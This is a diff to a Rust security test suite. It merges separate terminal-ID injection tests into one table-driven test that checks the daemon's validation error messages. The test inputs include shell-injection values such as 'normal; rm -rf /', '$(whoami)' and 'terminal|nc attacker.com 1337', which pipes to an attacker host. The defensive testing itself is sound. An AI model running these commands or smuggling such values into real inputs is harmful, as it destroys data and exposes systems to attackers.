@@ -4,7 +4,7 @@
 
 mod common;
 
-use common::{cleanup_all_loom_sessions, TestClient, TestDaemon};
+use common::{cleanup_all_loom_sessions, TestClient, TestDaemon, IPC_RESPONSE_TIMEOUT};
 use serial_test::serial;
 
 /// Cleanup helper to run before/after each test.
@@ -27,156 +27,6 @@ use serial_test::serial;
 /// test group (`max-threads = 1`, see `.config/nextest.toml` /
 /// `loom-daemon/src/lib.rs`) precisely because of hazards like this one.
 fn setup() {
-    cleanup_all_loom_sessions();
-}
-
-/// Security Test 1: Reject terminal ID with shell injection characters (semicolon)
-#[tokio::test]
-#[serial]
-async fn test_reject_injection_semicolon() {
-    setup();
-
-    let daemon = TestDaemon::start().await.expect("Failed to start daemon");
-    let mut client = TestClient::connect(daemon.socket_path())
-        .await
-        .expect("Failed to connect");
-
-    // Attempt to create terminal with malicious ID containing semicolon
-    let malicious_id = "normal; rm -rf /";
-    let result = client.create_terminal(malicious_id, None).await;
-
-    // Should fail with validation error
-    assert!(result.is_err(), "Terminal creation with semicolon should be rejected");
-
-    // Cleanup
-    cleanup_all_loom_sessions();
-}
-
-/// Security Test 2: Reject terminal ID with command substitution
-#[tokio::test]
-#[serial]
-async fn test_reject_injection_command_substitution() {
-    setup();
-
-    let daemon = TestDaemon::start().await.expect("Failed to start daemon");
-    let mut client = TestClient::connect(daemon.socket_path())
-        .await
-        .expect("Failed to connect");
-
-    // Attempt with $() command substitution
-    let malicious_id = "$(whoami)";
-    let result = client.create_terminal(malicious_id, None).await;
-
-    assert!(
-        result.is_err(),
-        "Terminal creation with command substitution should be rejected"
-    );
-
-    // Cleanup
-    cleanup_all_loom_sessions();
-}
-
-/// Security Test 3: Reject terminal ID with pipe character
-#[tokio::test]
-#[serial]
-async fn test_reject_injection_pipe() {
-    setup();
-
-    let daemon = TestDaemon::start().await.expect("Failed to start daemon");
-    let mut client = TestClient::connect(daemon.socket_path())
-        .await
-        .expect("Failed to connect");
-
-    // Attempt with pipe
-    let malicious_id = "terminal|nc attacker.com 1337";
-    let result = client.create_terminal(malicious_id, None).await;
-
-    assert!(result.is_err(), "Terminal creation with pipe should be rejected");
-
-    // Cleanup
-    cleanup_all_loom_sessions();
-}
-
-/// Security Test 4: Reject terminal ID with backticks
-#[tokio::test]
-#[serial]
-async fn test_reject_injection_backticks() {
-    setup();
-
-    let daemon = TestDaemon::start().await.expect("Failed to start daemon");
-    let mut client = TestClient::connect(daemon.socket_path())
-        .await
-        .expect("Failed to connect");
-
-    // Attempt with backtick command substitution
-    let malicious_id = "`whoami`";
-    let result = client.create_terminal(malicious_id, None).await;
-
-    assert!(result.is_err(), "Terminal creation with backticks should be rejected");
-
-    // Cleanup
-    cleanup_all_loom_sessions();
-}
-
-/// Security Test 5: Reject terminal ID with ampersand (background execution)
-#[tokio::test]
-#[serial]
-async fn test_reject_injection_ampersand() {
-    setup();
-
-    let daemon = TestDaemon::start().await.expect("Failed to start daemon");
-    let mut client = TestClient::connect(daemon.socket_path())
-        .await
-        .expect("Failed to connect");
-
-    // Attempt with ampersand
-    let malicious_id = "terminal & evil-command";
-    let result = client.create_terminal(malicious_id, None).await;
-
-    assert!(result.is_err(), "Terminal creation with ampersand should be rejected");
-
-    // Cleanup
-    cleanup_all_loom_sessions();
-}
-
-/// Security Test 6: Reject terminal ID with newline
-#[tokio::test]
-#[serial]
-async fn test_reject_injection_newline() {
-    setup();
-
-    let daemon = TestDaemon::start().await.expect("Failed to start daemon");
-    let mut client = TestClient::connect(daemon.socket_path())
-        .await
-        .expect("Failed to connect");
-
-    // Attempt with newline injection
-    let malicious_id = "terminal\nrm -rf /";
-    let result = client.create_terminal(malicious_id, None).await;
-
-    assert!(result.is_err(), "Terminal creation with newline should be rejected");
-
-    // Cleanup
-    cleanup_all_loom_sessions();
-}
-
-/// Security Test 7: Reject empty terminal ID
-#[tokio::test]
-#[serial]
-async fn test_reject_empty_id() {
-    setup();
-
-    let daemon = TestDaemon::start().await.expect("Failed to start daemon");
-    let mut client = TestClient::connect(daemon.socket_path())
-        .await
-        .expect("Failed to connect");
-
-    // Attempt with empty ID
-    let result = client.create_terminal("", None).await;
-
-    assert!(result.is_err(), "Empty terminal ID should be rejected");
-
-    // Cleanup
     cleanup_all_loom_sessions();
 }
 
@@ -211,10 +61,10 @@ async fn test_accept_valid_ids() {
     cleanup_all_loom_sessions();
 }
 
-/// Security Test 9: Reject terminal ID with special shell characters
+/// Reject invalid terminal IDs without losing the daemon connection.
 #[tokio::test]
 #[serial]
-async fn test_reject_various_shell_chars() {
+async fn test_reject_invalid_terminal_ids() {
     setup();
 
     let daemon = TestDaemon::start().await.expect("Failed to start daemon");
@@ -223,7 +73,7 @@ async fn test_reject_various_shell_chars() {
         .expect("Failed to connect");
 
     // Test various problematic characters
-    let malicious_chars = vec![
+    let invalid_ids = [
         "terminal>file",
         "terminal<file",
         "terminal*",
@@ -237,13 +87,28 @@ async fn test_reject_various_shell_chars() {
         "terminal.test", // dots are commonly used in identifiers, but not allowed here
         "terminal@test", // @ is also risky
         "terminal#test", // # starts comments in shells
+        "normal; rm -rf /",
+        "$(whoami)",
+        "terminal|nc attacker.com 1337",
+        "`whoami`",
+        "terminal & evil-command",
+        "terminal\nrm -rf /",
+        "",
     ];
 
-    for malicious_id in malicious_chars {
-        let result = client.create_terminal(malicious_id, None).await;
+    for id in invalid_ids {
+        let error = match client.create_terminal(id, None).await {
+            Err(error) => error,
+            Ok(_) => panic!("the daemon accepted {id:?} as a terminal ID"),
+        };
+        let expected_message = if id.is_empty() {
+            "Terminal ID cannot be empty"
+        } else {
+            "Invalid terminal ID:"
+        };
         assert!(
-            result.is_err(),
-            "Terminal ID with special character '{malicious_id}' should be rejected"
+            error.to_string().contains(expected_message),
+            "expected terminal ID validation for {id:?}, got {error:#}"
         );
     }
 
@@ -340,13 +205,17 @@ async fn test_reject_malicious_json() {
     let mut reader = BufReader::new(stream);
     let mut response = String::new();
     let read_result =
-        tokio::time::timeout(tokio::time::Duration::from_secs(2), reader.read_line(&mut response))
-            .await;
+        tokio::time::timeout(IPC_RESPONSE_TIMEOUT, reader.read_line(&mut response)).await;
 
     // The daemon must answer the unparseable request with an error response
     // (serde_json's recursion limit rejects the nesting), not silently accept it.
     let read_len = read_result
-        .expect("Daemon did not respond to deeply nested JSON within 2s")
+        .unwrap_or_else(|e| {
+            panic!(
+                "Daemon did not respond to deeply nested JSON within {}s: {e}",
+                IPC_RESPONSE_TIMEOUT.as_secs()
+            )
+        })
         .expect("Failed to read response");
     assert!(read_len > 0, "Daemon closed the connection without an error response");
     assert!(
